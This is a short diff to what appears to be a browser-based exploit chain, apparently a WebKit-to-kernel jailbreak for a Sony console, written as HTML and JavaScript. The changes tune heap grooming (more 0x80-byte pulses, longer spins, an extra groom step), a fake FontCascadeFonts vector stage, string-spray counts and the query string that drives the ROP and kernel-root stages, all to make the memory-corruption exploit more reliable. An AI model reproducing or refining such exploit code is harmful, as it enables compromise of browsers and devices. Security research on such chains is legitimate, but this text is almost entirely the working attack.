@@ -973,7 +973,7 @@ body{font:16px/1.55 "Cascadia Mono","Consolas","Courier New",monospace;padding:2
        3. Short spin (sub-ms) to let any deferred sweeper runs complete.
      The pulse count is intentionally small (256 buffers) so it finishes in
      under 1ms and doesn't itself fragment the heap. */
-  const groomPulseCount = 256;
+  const groomPulseCount = 512;
   const groomPulseSize = 128;      // 0x80, same as FontCascadeFonts
   function groomHeap(label) {
     // pulse: allocate + deref to push freelists forward
@@ -987,7 +987,7 @@ body{font:16px/1.55 "Cascadia Mono","Consolas","Courier New",monospace;padding:2
       else if (window && typeof window.gc === "function") window.gc();
     } catch (_) {}
     // micro-spin to let deferred sweep complete
-    var end = performance.now() + 0.5;
+    var end = performance.now() + 2;
     while (performance.now() < end) {}
     if (label) log("GROOM", label);
   }
@@ -1656,7 +1656,8 @@ body{font:16px/1.55 "Cascadia Mono","Consolas","Courier New",monospace;padding:2
      env151 root runs with six faulted in UMA/KQ.  TRIM frees this graph with
      the others before the KQ phase. */
 
-  groomHeap("s1→s2");
+  groomHeap("s1→s2a");
+  groomHeap("s1→s2b");
 
   // ---------------- Stage 2: fake FCF vector m_buffer=H0,cap=1,size=1 (retries) ----------------
   let r2 = null;
@@ -1750,8 +1751,8 @@ body{font:16px/1.55 "Cascadia Mono","Consolas","Courier New",monospace;padding:2
        getter B fires before or after the vector append frees H0, the freed
        slot lands in a primed freelist where the next 0x80 alloc (the string
        spray) reclaims it predictably. */
-    var preMeasurePulse = new Array(128);
-    for (var pi = 0; pi < 128; pi++) preMeasurePulse[pi] = new ArrayBuffer(128);
+    var preMeasurePulse = new Array(256);
+    for (var pi = 0; pi < 256; pi++) preMeasurePulse[pi] = new ArrayBuffer(128);
     preMeasurePulse = null;
 
     log("S2-MEASURE-BEGIN", "attempt=" + a + " H0=" + hex(H0) +
@@ -4252,6 +4253,7 @@ body{font:16px/1.55 "Cascadia Mono","Consolas","Courier New",monospace;padding:2
      up to three trials. */
   var qAuto = "run=1&local1=DFHeiW5-A-SONY&s1Attempts=5&s2Attempts=8&s3Attempts=8&s4Attempts=8&abLens=128&abPerEntry=64&readBytes=1024&strCount=1536&s5Attempts=6&flushCount=0&auto=1&autoMax=7&cellscan=1&cellMax=8388608&cellTargets=4&cellHits=32&cellAny=1&scanBytes=4194304&smallScanBytes=4194304&cellpivot=1&rip=1&cellpivotApi=1&cellEarlyAb=1&cellNeedView=1&cellScanBudgetMs=45000&abScanMax=16777216&viewCellScanMax=20971520&baseScan=33554432&envtest=1&persistsetup=1&persistcall=1&v=env157&oob=1&dry=1&aio=1&aioN=64&reuse=1&s2range=cjk&s2restore=1&s6pool=12&cellAnyFirst=1&cellAnyProbe=0&smallMarkerHits=4096&smallMarkerMinScan=1048576&cellAnyMax=8388608&abRefMax=4&viewCellScan=0&s1parityTries=8";
   var qRootAuto = qAuto
+    .replace("strCount=1536", "strCount=2048")
     .replace("auto=1&autoMax=7", "auto=1&autoMax=5") +
     "&kq=1&autoroot=1&trimchain=1&root=1&kqtrace=4&hentrace=1";
 
